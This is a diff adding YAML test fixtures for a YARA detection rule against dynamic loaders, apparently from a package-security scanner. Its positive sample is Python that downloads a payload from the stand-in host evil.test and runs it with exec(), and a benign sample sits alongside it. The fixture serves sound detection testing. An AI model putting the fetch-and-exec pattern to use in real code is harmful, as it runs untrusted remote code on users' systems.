@@ -1,0 +1,36 @@
+# Fixtures for YARA rule `threat-runtime-dynamic-loader` (threat-runtime-dynamic-loader.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-runtime-dynamic-loader.py
+    content: |
+      # Positive test for threat-runtime-dynamic-loader.
+      # Dynamic import + network download + execution of the fetched payload.
+      import importlib
+      import requests
+
+      mod = importlib.import_module("os")
+      payload = requests.get("http://evil.test/stage2").text
+      exec(payload)
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-runtime-dynamic-loader.py
+    content: |
+      # Legit: dynamic import of an optional dependency plus an unrelated HTTP call.
+      # The downloaded data is never exec'd, so this must NOT trip the dynamic loader.
+      import importlib
+      import requests
+
+
+      def get_plugin(name):
+          return importlib.import_module(name)
+
+
+      def fetch_version(url):
+          return requests.get(url, timeout=1).json()
